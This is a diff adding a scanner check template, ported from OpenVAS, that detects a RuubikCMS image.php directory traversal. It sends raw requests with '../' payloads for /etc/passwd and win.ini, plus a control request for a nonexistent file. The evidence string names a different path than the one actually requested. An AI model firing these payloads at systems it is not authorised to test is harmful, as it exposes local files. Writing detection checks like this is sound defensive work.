@@ -1,0 +1,126 @@
+# RuubikCMS extra/image.php f parameter directory traversal (no CVE)
+#
+# extra/image.php of RuubikCMS 1.1.0 and earlier returns the file named in its f parameter without confining it to
+# the image directory, so a "../" sequence reads arbitrary files.
+#
+# Detection (QoD 75, non-intrusive: read-only requests), under /ruubikcms, /cms and the web root:
+#   1. extra/image.php must answer 200.
+#   2. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   3. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_ruubikcms_50165.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.103312); improvement: nonexistent-file control.
+uid: af714229-3d91-430f-9d1a-b27f04de42d8
+name: "RuubikCMS image.php directory traversal"
+description: |
+  extra/image.php of RuubikCMS returns the file named in its f parameter without confining it to the image
+  directory, so a traversal sequence reads local files.
+
+  This check requests extra/image.php under the usual directories, then repeats the request with a traversal to
+  /etc/passwd or windows/win.ini and reports the CMS when the reply holds the file. The same request for a file that
+  cannot exist must not return one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [ruubikcms, traversal, file-read, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.ruubikcms.com/"
+  # OpenVAS/Greenbone NASL 2011/gb_ruubikcms_50165.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/ruubikcms", "/cms", ""]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-front
+    action: set_var
+    var_name: front
+    var_value: {status: 0, body: ""}
+
+  - id: fetch-front
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/extra/image.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: front
+
+  - id: gate
+    action: script
+    code: |
+      #{ ok: front.status == 200 }
+    store_as: gt
+
+  - id: probe-passwd
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/extra/image.php?f=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    condition: "gt.ok"
+    port: "{{port}}"
+    send: "GET {{dir}}/extra/image.php?f=../../../../../../../../../../../../../../../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'gt.ok && (pw.connected || wi.connected)'
+    send: "GET {{dir}}/extra/image.php?f=../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/{{g.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "RuubikCMS extra/image.php f parameter local file inclusion"
+        description: "extra/image.php returned a local file for a traversal in the f parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade RuubikCMS to a release that validates the f parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/sources/javascript/extra/image.php with a traversal in f returned a local file"
+      stop: true
